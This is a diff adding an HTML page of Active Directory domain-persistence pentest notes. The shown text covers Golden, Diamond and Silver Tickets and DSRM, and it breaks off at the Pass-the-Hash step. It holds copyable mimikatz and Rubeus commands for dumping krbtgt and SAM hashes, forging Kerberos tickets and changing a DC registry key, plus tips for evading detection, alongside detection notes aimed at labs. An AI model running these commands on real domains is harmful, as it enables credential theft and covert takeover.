@@ -1,0 +1,605 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Domain Persistence | AD notes</title>
+<meta name="description" content="Keep your access after Domain Admin: forged tickets, DSRM, AdminSDHolder and ACL backdoors.">
+<link rel="alternate" hreflang="ar" href="../AD-Domain-Persistence.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Domain Persistence | AD notes">
+<meta property="og:description" content="Keep your access after Domain Admin: forged tickets, DSRM, AdminSDHolder and ACL backdoors.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/en/AD-Domain-Persistence.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="../assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="../" data-ui="{&quot;lang&quot;:&quot;en&quot;,&quot;copied&quot;:&quot;Copied&quot;,&quot;copyFail&quot;:&quot;Copy by hand&quot;,&quot;none&quot;:&quot;No results for “{q}”. Try a shorter word or the technique’s name.&quot;,&quot;other&quot;:&quot;Search the Arabic version&quot;,&quot;count&quot;:&quot;{n} results&quot;,&quot;first&quot;:&quot;First {m} of {n} results&quot;,&quot;fail&quot;:&quot;The search file did not load. Check that the assets folder is next to the pages.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>Contents</span></button>
+<a class="brand" href="index.html">AD notes</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>Search the notes</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="Switch between light and dark" title="Switch between light and dark"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="../AD-Domain-Persistence.html" lang="ar" hreflang="ar">العربية</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li class="cur"><a class="stop" href="AD-Domain-Persistence.html" aria-current="page" dir="ltr">Domain Persistence</a><ol class="toc"><li><a href="#AD-Domain-Persistence-s2">0. The idea of persistence and the &quot;gold&quot;</a><ol><li><a href="#AD-Domain-Persistence-s3">Comparing persistence strength</a></li></ol></li><li><a href="#AD-Domain-Persistence-s4">1. Golden Ticket</a><ol><li><a href="#AD-Domain-Persistence-s5">The idea</a></li><li><a href="#AD-Domain-Persistence-s6">Requirements</a></li><li><a href="#AD-Domain-Persistence-s7">mimikatz</a></li><li><a href="#AD-Domain-Persistence-s8">Rubeus</a></li><li><a href="#AD-Domain-Persistence-s9">Without files (via loader / BetterSafetyKatz)</a></li></ol></li><li><a href="#AD-Domain-Persistence-s10">2. Diamond Ticket</a><ol><li><a href="#AD-Domain-Persistence-s11">The idea</a></li><li><a href="#AD-Domain-Persistence-s12">Requirements</a></li><li><a href="#AD-Domain-Persistence-s13">Rubeus</a></li></ol></li><li><a href="#AD-Domain-Persistence-s14">3. Silver Ticket</a><ol><li><a href="#AD-Domain-Persistence-s15">The idea</a></li><li><a href="#AD-Domain-Persistence-s16">Requirements</a></li><li><a href="#AD-Domain-Persistence-s17">Rubeus</a></li><li><a href="#AD-Domain-Persistence-s18">mimikatz</a></li></ol></li><li><a href="#AD-Domain-Persistence-s19">4. DSRM (Directory Services Restore Mode)</a><ol><li><a href="#AD-Domain-Persistence-s20">The idea</a></li><li><a href="#AD-Domain-Persistence-s21">Exploitation steps</a></li></ol></li><li><a href="#AD-Domain-Persistence-s25">5. Custom SSP (Security Support Provider)</a><ol><li><a href="#AD-Domain-Persistence-s26">The idea</a></li><li><a href="#AD-Domain-Persistence-s27">Method 1: Drop DLL + Registry</a></li><li><a href="#AD-Domain-Persistence-s28">Method 2: Inject into LSASS (in memory)</a></li></ol></li><li><a href="#AD-Domain-Persistence-s29">6. Skeleton Key</a><ol><li><a href="#AD-Domain-Persistence-s30">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s31">7. DCShadow</a><ol><li><a href="#AD-Domain-Persistence-s32">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s33">8. SID History</a><ol><li><a href="#AD-Domain-Persistence-s34">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s35">9. AdminSDHolder</a><ol><li><a href="#AD-Domain-Persistence-s36">The idea</a></li><li><a href="#AD-Domain-Persistence-s37">Exploitation (as Domain Admin)</a></li></ol></li><li><a href="#AD-Domain-Persistence-s43">10. ACL backdoors on the Domain Root (DCSync Persistence)</a><ol><li><a href="#AD-Domain-Persistence-s44">The idea</a></li><li><a href="#AD-Domain-Persistence-s45">Adding DCSync rights</a></li><li><a href="#AD-Domain-Persistence-s46">Confirm and run DCSync</a></li></ol></li><li><a href="#AD-Domain-Persistence-s47">11. Shadow Credentials (msDS-KeyCredentialLink)</a><ol><li><a href="#AD-Domain-Persistence-s48">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s49">12. Golden Certificate (ADCS)</a><ol><li><a href="#AD-Domain-Persistence-s50">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s51">13. Golden gMSA</a><ol><li><a href="#AD-Domain-Persistence-s52">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s53">14. Security Descriptors (WMI / WinRM / Registry Backdoors)</a><ol><li><a href="#AD-Domain-Persistence-s54">The idea</a></li></ol></li><li><a href="#AD-Domain-Persistence-s60">15. Domain DPAPI Backup Key</a><ol><li><a href="#AD-Domain-Persistence-s61">The idea</a></li><li><a href="#AD-Domain-Persistence-s62">Extraction and use</a></li></ol></li><li><a href="#AD-Domain-Persistence-s63">Defense &amp; Recovery</a></li><li><a href="#AD-Domain-Persistence-s64">References</a></li></ol></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Domain-Persistence-s1">Active Directory – Domain Persistence</h1>
+<p class="need b3"><span>Where you start:</span> You are Domain Admin</p>
+
+<blockquote>
+<p class="k k-intro">Notes on persistence techniques in Active Directory: how to keep control of the domain <strong>after</strong> you reach Domain Admin / DA. Every technique comes with an explanation, the commands, the tools (GitHub badge), how long it lasts, and how it is detected.</p>
+<p class="k k-warn">All of these techniques assume you <strong>already have high privileges</strong> (Domain Admin or access to the DC). This is persistence, not privilege escalation.</p>
+<p class="k k-warn">For use in labs and authorized tests only.</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s2"><span class="num">0.</span> The idea of persistence and the &quot;gold&quot; <a class="anchor" href="#AD-Domain-Persistence-s2" aria-label="Link to this section">#</a></h2>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    DA[Domain Admin / access to the DC] --&gt; SECRET{Which secret do you steal?}
+    SECRET --&gt;|krbtgt hash/AES| GT[Golden Ticket&lt;br/&gt;forge any TGT]
+    SECRET --&gt;|service/computer hash| ST[Silver Ticket&lt;br/&gt;forge a TGS for a service]
+    SECRET --&gt;|CA private key| GC[Golden Certificate&lt;br/&gt;forge certificates]
+    SECRET --&gt;|KDS root key| GG[Golden gMSA&lt;br/&gt;compute gMSA passwords]
+    SECRET --&gt;|DSRM hash| DSRM[DSRM Admin&lt;br/&gt;PTH to the DC]
+    DA --&gt; ACL[ACL Backdoors&lt;br/&gt;AdminSDHolder / DCSync]
+    DA --&gt; KEY[msDS-KeyCredentialLink&lt;br/&gt;Shadow Credentials]
+    DA --&gt; LSASS[Skeleton Key / SSP&lt;br/&gt;in the DC's memory]</pre></figure>
+<p class="k k-note"><strong>The core idea:</strong> all the Golden/Silver/Certificate/gMSA techniques rely on stealing a <strong>long-term secret</strong> from the domain. That secret stays valid until it <strong>changes</strong>, and most of these secrets rarely change (<code>krbtgt</code>, the CA key, the KDS root key, DSRM), which is why the persistence keeps working for months or years.</p>
+<h3 id="AD-Domain-Persistence-s3">Comparing persistence strength <a class="anchor" href="#AD-Domain-Persistence-s3" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Technique</th>
+<th>Secret required</th>
+<th>How long it lasts</th>
+<th>Detection</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>DPAPI Domain Backup Key</strong></td>
+<td>The backup key</td>
+<td>☠️ Practically never changes</td>
+<td>Very hard</td>
+</tr>
+<tr>
+<td><strong>Golden gMSA</strong></td>
+<td>KDS root key</td>
+<td>☠️ No known way to rotate it</td>
+<td>Hard</td>
+</tr>
+<tr>
+<td><strong>Golden Certificate</strong></td>
+<td>CA private key</td>
+<td>🔥🔥🔥🔥🔥 (until the CA is renewed, years)</td>
+<td>Medium (ADCS logs)</td>
+</tr>
+<tr>
+<td><strong>DSRM</strong></td>
+<td>DSRM hash</td>
+<td>🔥🔥🔥🔥🔥 (rarely changes)</td>
+<td>registry key alert</td>
+</tr>
+<tr>
+<td><strong>Golden Ticket</strong></td>
+<td>krbtgt hash/AES</td>
+<td>🔥🔥🔥🔥 (until krbtgt changes <strong>twice</strong>)</td>
+<td>Medium (Kerberos anomalies)</td>
+</tr>
+<tr>
+<td><strong>AdminSDHolder / ACL</strong></td>
+<td>— (a permanent change)</td>
+<td>🔥🔥🔥🔥 (until fixed by hand)</td>
+<td>ACL monitoring</td>
+</tr>
+<tr>
+<td><strong>Shadow Credentials</strong></td>
+<td>Write on the target</td>
+<td>🔥🔥🔥 (until the key is removed)</td>
+<td>KeyCredentialLink audit</td>
+</tr>
+<tr>
+<td><strong>Silver Ticket</strong></td>
+<td>service/machine hash</td>
+<td>🔥🔥 (until the service password changes)</td>
+<td>Hard (no DC traffic)</td>
+</tr>
+<tr>
+<td><strong>Skeleton Key</strong></td>
+<td>— (in LSASS)</td>
+<td>🔥 (gone when the DC reboots)</td>
+<td>LSASS / patch alert</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Domain-Persistence-s4"><span class="num">1.</span> Golden Ticket <a class="anchor" href="#AD-Domain-Persistence-s4" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a>
+<a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Domain-Persistence-s5">The idea <a class="anchor" href="#AD-Domain-Persistence-s5" aria-label="Link to this section">#</a></h3>
+<p>A <strong>Golden Ticket</strong> is a <strong>forged TGT</strong> (Ticket-Granting Ticket). The TGT is encrypted and signed with the key of the <strong><code>krbtgt</code></strong> account. As long as you hold the <code>krbtgt</code> hash, you can build a TGT <strong>from scratch</strong> for any user (even one that does not exist), with any privileges, and use it on any service in the domain. The DC trusts any TGT correctly encrypted with the <code>krbtgt</code> key, no questions asked.</p>
+<h3 id="AD-Domain-Persistence-s6">Requirements <a class="anchor" href="#AD-Domain-Persistence-s6" aria-label="Link to this section">#</a></h3>
+<ul>
+<li><strong>Domain name:</strong> <code>(Get-ADDomain).DNSRoot</code></li>
+<li><strong>Domain SID:</strong> <code>(Get-ADDomain).DomainSID.Value</code></li>
+<li><strong>The <code>krbtgt</code> hash</strong> (NTLM/RC4 or AES), obtained through DCSync or from the DC.</li>
+<li><strong>The user to impersonate</strong> (usually Administrator).</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">get the krbtgt hash with DCSync</bdi></span>
+Invoke-Mimikatz -Command '&quot;lsadump::dcsync /user:&lt;domain&gt;\krbtgt&quot;'</code></pre></div>
+<h3 id="AD-Domain-Persistence-s7">mimikatz <a class="anchor" href="#AD-Domain-Persistence-s7" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /krbtgt:&lt;NTLM_HASH&gt; /ptt
+
+<span class="c"># <bdi dir="ltr">with full control over the ticket's properties</bdi></span>
+kerberos::golden /user:Administrator /domain:wargrey.mon /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /krbtgt:&lt;NTLM_HASH&gt; /id:500 /groups:512 /startoffset:0 /endin:600 /renewmax:10080 /ptt</code></pre></div>
+<p class="k k-note"><strong>The options explained:</strong></p>
+<ul>
+<li><code>/user</code>: the user name the ticket is made for.</li>
+<li><code>/sid</code>: the Domain SID.</li>
+<li><code>/krbtgt</code>: the krbtgt RC4 (NTLM) hash (or <code>/aes256</code> for the stronger key).</li>
+<li><code>/id:500</code>: the RID (500 = Administrator).</li>
+<li><code>/groups:512</code>: the group RIDs (512 = Domain Admins).</li>
+<li><code>/startoffset:0 /endin:600 /renewmax:10080</code>: the ticket starts now, is valid for 600 minutes, and is renewable for 7 days.</li>
+<li><code>/ptt</code>: <strong>Pass-The-Ticket</strong>, injects the ticket straight into the current session.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> The default creates tickets with a <strong>10-year</strong> lifetime = an obvious red flag. <strong>Keep the lifetime normal</strong> (<code>/endin:600 /renewmax:10080</code>). Use <strong>AES256</strong> (<code>/aes256</code>) instead of RC4 to avoid the &quot;encryption downgrade&quot; MDI detects. Changing <code>/startoffset</code> does not help.</p>
+<h3 id="AD-Domain-Persistence-s8">Rubeus <a class="anchor" href="#AD-Domain-Persistence-s8" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe golden /aes256:&lt;AES256_KEY&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /user:Administrator /ldap /printcmd</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>/ldap</code> makes Rubeus ask the DC for the user&#39;s real values (flags, groups, pgid, netbios) so the ticket looks <strong>exactly like a real one</strong>, which is closer to reality (quieter). It sends 3 LDAP queries:</p>
+<ol>
+<li>The user&#39;s flags from <code>/user</code>.</li>
+<li><code>/groups</code>, <code>/pgid</code>, <code>/minpassage</code> and <code>/maxpassage</code>.</li>
+<li>The netbios name of the current domain.</li>
+</ol>
+<p class="k k-warn">If you collected these values earlier, put them in the command by hand instead of <code>/ldap</code> (slightly quieter, with fewer LDAP queries). <code>/printcmd</code> prints the ready-made command without creating the ticket.</p>
+<h3 id="AD-Domain-Persistence-s9">Without files (via loader / BetterSafetyKatz) <a class="anchor" href="#AD-Domain-Persistence-s9" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>BetterSafetyKatz.exe &quot;kerberos::golden /User:Administrator /domain:us.techcorp.local /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /krbtgt:&lt;NTLM_HASH&gt; /startoffset:0 /endin:600 /renewmax:10080 /ptt&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-opsec"><strong>Detection:</strong> a TGT with an odd lifetime, an encryption downgrade to RC4, or a ticket for a user that does not exist: MDI detects all of these. <strong>Event 4769</strong> (TGS request) without a matching <strong>4768</strong> (TGT request) = a Golden Ticket indicator.</p>
+<h2 id="AD-Domain-Persistence-s10"><span class="num">2.</span> Diamond Ticket <a class="anchor" href="#AD-Domain-Persistence-s10" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Domain-Persistence-s11">The idea <a class="anchor" href="#AD-Domain-Persistence-s11" aria-label="Link to this section">#</a></h3>
+<p>How it differs from Golden:</p>
+<ul>
+<li><strong>Golden Ticket</strong> = <strong>forging</strong> a TGT from scratch (no real TGT request was ever sent to the DC).</li>
+<li><strong>Diamond Ticket</strong> = <strong>modifying</strong> a real TGT: you request a normal TGT from the DC, decrypt it with the <code>krbtgt</code> key (AES), change its contents (groups, user), and re-encrypt it.</li>
+</ul>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    REQ[Request a real TGT from the DC] --&gt; DEC[Decrypt it with the krbtgt AES key]
+    DEC --&gt; MOD[Modify the PAC&lt;br/&gt;groups / user]
+    MOD --&gt; ENC[Re-encrypt it with the krbtgt key]
+    ENC --&gt; USE[A TGT that looks 100% real]</pre></figure>
+<p class="k k-note"><strong>Why is it quieter (OPSEC)?</strong></p>
+<ul>
+<li><strong>The ticket times are real</strong> because it is an original TGT issued by the DC (not forged values that might look wrong).</li>
+<li>There is a <strong>real TGT request (4768)</strong> matching the TGS requests, so there is no &quot;TGS without a TGT&quot; to give it away like Golden.</li>
+</ul>
+<h3 id="AD-Domain-Persistence-s12">Requirements <a class="anchor" href="#AD-Domain-Persistence-s12" aria-label="Link to this section">#</a></h3>
+<ul>
+<li>The <code>krbtgt</code> <strong>AES 256/128 key</strong> (or the user&#39;s own RC4/AES).</li>
+<li>A user to impersonate, the domain name, the DC name.</li>
+</ul>
+<h3 id="AD-Domain-Persistence-s13">Rubeus <a class="anchor" href="#AD-Domain-Persistence-s13" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">with an ordinary user's credentials</bdi></span>
+Rubeus.exe diamond /krbkey:&lt;AES256_KEY&gt; /user:studentx /password:StudentxPassword /enctype:aes /ticketuser:administrator /ticketuserid:500 /groups:512 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+
+<span class="c"># <bdi dir="ltr">using /tgtdeleg instead of credentials (if you have a session as a domain user)</bdi></span>
+Rubeus.exe diamond /krbkey:&lt;AES256_KEY&gt; /tgtdeleg /enctype:aes /ticketuser:administrator /ticketuserid:500 /groups:512 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt</code></pre></div>
+<p class="k k-note"><strong>The options explained:</strong></p>
+<ul>
+<li><code>/krbkey</code>: the <code>krbtgt</code> AES key.</li>
+<li><code>/user</code> + <code>/password</code>: a real account used to request the original TGT.</li>
+<li><code>/tgtdeleg</code>: an alternative to credentials; it gets a TGT for the current session with the delegation trick.</li>
+<li><code>/ticketuser</code> + <code>/ticketuserid</code>: the user to impersonate in the modified ticket.</li>
+<li><code>/createnetonly</code>: creates a hidden process (<code>logon type 9</code>) to hold the ticket without affecting your own session.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Clearly quieter than a Golden Ticket. You still need the <code>krbtgt</code> key.</p>
+<p class="k k-note"><strong>Why quieter? (the course summary):</strong></p>
+<ul>
+<li>Golden = <strong>forging</strong> a TGT, Diamond = <strong>modifying</strong> a real TGT → the ticket times (start / end / renew) are <strong>real</strong> because the DC issued them.</li>
+<li>With Golden there is no <strong>AS-REQ</strong> (TGT request) matching the TGS requests, because the ticket was forged offline, and that is exactly what gets detected. With Diamond there is a real TGT request in the logs.</li>
+</ul>
+<h2 id="AD-Domain-Persistence-s14"><span class="num">3.</span> Silver Ticket <a class="anchor" href="#AD-Domain-Persistence-s14" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Domain-Persistence-s15">The idea <a class="anchor" href="#AD-Domain-Persistence-s15" aria-label="Link to this section">#</a></h3>
+<p>A <strong>Silver Ticket</strong> is a <strong>forged TGS</strong> (Service Ticket) for a specific service on a specific server. It is encrypted with the hash of the <strong>service account</strong> (or machine account), not <code>krbtgt</code>. So its reach is <strong>limited to one service on one server</strong>, but its advantage is that it <strong>never talks to the DC</strong> (the ticket is presented directly to the service) → very hard to detect.</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th></th>
+<th>Golden</th>
+<th>Silver</th>
+</tr>
+</thead><tbody><tr>
+<td>Type</td>
+<td>Forged TGT</td>
+<td>Forged TGS</td>
+</tr>
+<tr>
+<td>Key</td>
+<td><code>krbtgt</code></td>
+<td>The service / machine account</td>
+</tr>
+<tr>
+<td>Reach</td>
+<td>The whole domain</td>
+<td>One service on one server</td>
+</tr>
+<tr>
+<td>Talks to the DC?</td>
+<td>Yes</td>
+<td>❌ No (quieter)</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Domain-Persistence-s16">Requirements <a class="anchor" href="#AD-Domain-Persistence-s16" aria-label="Link to this section">#</a></h3>
+<ul>
+<li><strong>The service account&#39;s hash</strong> (or the <strong>machine&#39;s NTLM hash</strong> if the service runs as the machine account).</li>
+<li><strong>Domain SID</strong>.</li>
+<li>The service&#39;s <strong>SPN</strong> (or the machine&#39;s hostname).</li>
+<li>The user to impersonate.</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">get the machine's NTLM hash</bdi></span>
+Invoke-Mimikatz -Command '&quot;lsadump::lsa /patch&quot;'</code></pre></div>
+<h3 id="AD-Domain-Persistence-s17">Rubeus <a class="anchor" href="#AD-Domain-Persistence-s17" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe silver /service:MSSQLSvc/pdc.wargrey.mon:1433 /rc4:&lt;NTLM_HASH&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /user:Administrator /domain:wargrey.mon /ptt
+
+Rubeus.exe silver /service:http/dcorp-dc.dollarcorp.moneycorp.local /rc4:&lt;NTLM_HASH&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /user:Administrator /domain:dollarcorp.moneycorp.local /ldap /ptt</code></pre></div>
+<h3 id="AD-Domain-Persistence-s18">mimikatz <a class="anchor" href="#AD-Domain-Persistence-s18" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>kerberos::golden /user:Administrator /rc4:&lt;NTLM_HASH&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /target:dcorp-dc.dollarcorp.moneycorp.local /domain:dollarcorp.moneycorp.local /service:HOST /ptt</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> In mimikatz you use the same <code>kerberos::golden</code> command but add <code>/target</code> (the server), <code>/service</code> (the service type) and <code>/rc4</code> (the machine/service hash), and it produces a silver ticket instead of a golden one.</p>
+<p class="k k-note"><strong>Which service to target?</strong> It depends on what you want to do:</p>
+<ul>
+<li><code>CIFS</code> → access to files and shares.</li>
+<li><code>HOST</code> → running commands / scheduled tasks.</li>
+<li><code>HOST</code> + <code>RPCSS</code> → WMI.</li>
+<li><code>HTTP</code> → WinRM / PowerShell Remoting (+ <code>WSMAN</code> sometimes).</li>
+<li><code>LDAP</code> → DCSync (if the server is a DC).</li>
+<li><code>MSSQLSvc</code> → SQL Server login.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span><span class="sig low" role="img" aria-label="Quiet"></span> The quietest ticket technique because it does not talk to the DC. Its drawback is its limited reach. If you target <code>LDAP</code> on the DC, you can use it for DCSync.</p>
+<h2 id="AD-Domain-Persistence-s19"><span class="num">4.</span> DSRM (Directory Services Restore Mode) <a class="anchor" href="#AD-Domain-Persistence-s19" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SafetyKatz"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SafetyKatz</a></p>
+<h3 id="AD-Domain-Persistence-s20">The idea <a class="anchor" href="#AD-Domain-Persistence-s20" aria-label="Link to this section">#</a></h3>
+<p><strong>DSRM</strong> is a special boot mode for the DC, used when the AD service fails. Every DC has a <strong>Local Administrator</strong> named &quot;Administrator&quot; whose password is <strong>the DSRM password</strong> (set when the server is promoted to a DC, or with <code>ntdsutil</code>). That account is:</p>
+<ul>
+<li><strong>Local</strong> to the DC (not a domain account) → its hash is in the <strong>SAM</strong>, not NTDS.</li>
+<li>Its password <strong>rarely changes</strong> → excellent persistence.</li>
+<li>It outlives <code>krbtgt</code> through sheer neglect (only the <strong>DPAPI Domain Backup Keys</strong> last longer).</li>
+</ul>
+<figure><img src="../images/4.png" alt="The DSRM password while promoting a server to a DC" width="540" height="397" loading="lazy" decoding="async"><figcaption>The DSRM password is set once when the server is promoted to a Domain Controller (or with <code>ntdsutil</code>), and it is usually forgotten and never changed → which is what makes it strong persistence.</figcaption></figure>
+<h3 id="AD-Domain-Persistence-s21">Exploitation steps <a class="anchor" href="#AD-Domain-Persistence-s21" aria-label="Link to this section">#</a></h3>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    A[1. Hold Domain Admin] --&gt; B[2. Extract the DSRM hash from the SAM on the DC]
+    B --&gt; C[3. Edit the registry: DsrmAdminLogonBehavior = 2]
+    C --&gt; D[4. Pass-the-Hash with the DSRM account on the DC]
+    D --&gt; E[Shell on the DC]</pre></figure>
+<h4 id="AD-Domain-Persistence-s22">1) Extract the DSRM hash (needs DA) <a class="anchor" href="#AD-Domain-Persistence-s22" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SafetyKatz.exe &quot;token::elevate&quot; &quot;lsadump::sam&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It reads the DC&#39;s local <strong>SAM</strong>. The first &quot;Administrator&quot; entry is the DSRM hash, <strong>completely different</strong> from the Domain Administrator&#39;s hash.</p>
+<h4 id="AD-Domain-Persistence-s23">2) Edit the registry (the critical point ) <a class="anchor" href="#AD-Domain-Persistence-s23" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>winrs -r:dcorp-dc cmd
+reg add &quot;HKLM\System\CurrentControlSet\Control\Lsa&quot; /v &quot;DsrmAdminLogonBehavior&quot; /t REG_DWORD /d 2 /f</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> By default the DSRM account is <strong>denied network logon</strong> (it is meant for the console only). The value <code>2</code> lets it perform a network logon with the hash. ⚠️ <strong>Any change to this key = a clear security incident</strong> (the Blue Team alerts on it).</p>
+<h4 id="AD-Domain-Persistence-s24">3) Pass-the-Hash <a class="anchor" href="#AD-Domain-Persistence-s24" aria-label="Link to this section">#</a></h4>
